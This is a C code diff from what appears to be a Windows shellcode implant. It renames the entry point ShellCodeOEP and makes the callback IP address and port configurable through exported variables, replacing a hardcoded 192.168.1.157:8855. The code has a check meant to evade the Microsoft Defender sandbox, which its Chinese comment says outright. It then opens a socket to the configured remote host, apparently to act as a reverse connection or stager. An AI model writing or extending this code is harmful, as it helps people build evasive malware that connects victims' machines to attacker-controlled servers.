@@ -188,15 +188,20 @@ FARPROC MyGetProcAddress(HMODULE hDll, char* szFuncName)
 	return NULL;
 }*/
 
+SC_EXPORT_DATA(WORD, Port)
+SC_EXPORT_DATA(UCHAR, ip1)
+SC_EXPORT_DATA(UCHAR, ip2)
+SC_EXPORT_DATA(UCHAR, ip3)
+SC_EXPORT_DATA(UCHAR, ip4)
+
 typedef  void (WINAPI *InitEnv)(PSCENV pEnv);
 SC_EXPORT_DATA(InitEnv, import_InitEnv)
 SC_EXPORT_DATA(InitEnv, import_adda)
 //函数入口点
-SC_EXPORT void ShellCodeOEP()
+SC_EXPORT void first_ShellCodeOEP()
 {
 	SCENV env;
 	import_InitEnv(&env);
-
 	//沙箱 过微软自带的defender 沙箱
 	//-----------------------------------------
 	LASTINPUTINFO lii = { 0 };
@@ -209,7 +214,8 @@ SC_EXPORT void ShellCodeOEP()
 		env.m_pfnMessageBoxA(0, 0, 0, 0);
 		return;
 	}
-	import_adda(&env);
+
+	//import_adda(&env);
 	WSADATA wsaData;
 	SOCKET sock = INVALID_SOCKET;
 	Mysockaddr_in serv_addr;
@@ -220,12 +226,11 @@ SC_EXPORT void ShellCodeOEP()
 	if (sock == INVALID_SOCKET) return;
 	serv_addr.sin_family = AF_INET;
 
-
-	serv_addr.sin_port = env.m_pfnHtons(8855);
-	serv_addr.sin_addr.S_un.S_un_b.s_b1 = 192;
-	serv_addr.sin_addr.S_un.S_un_b.s_b2 = 168;
-	serv_addr.sin_addr.S_un.S_un_b.s_b3 = 1;
-	serv_addr.sin_addr.S_un.S_un_b.s_b4 = 157;
+	serv_addr.sin_port = env.m_pfnHtons(Port);
+	serv_addr.sin_addr.S_un.S_un_b.s_b1 = ip1;
+	serv_addr.sin_addr.S_un.S_un_b.s_b2 = ip2;
+	serv_addr.sin_addr.S_un.S_un_b.s_b3 = ip3;
+	serv_addr.sin_addr.S_un.S_un_b.s_b4 = ip4;
 
 	
 	
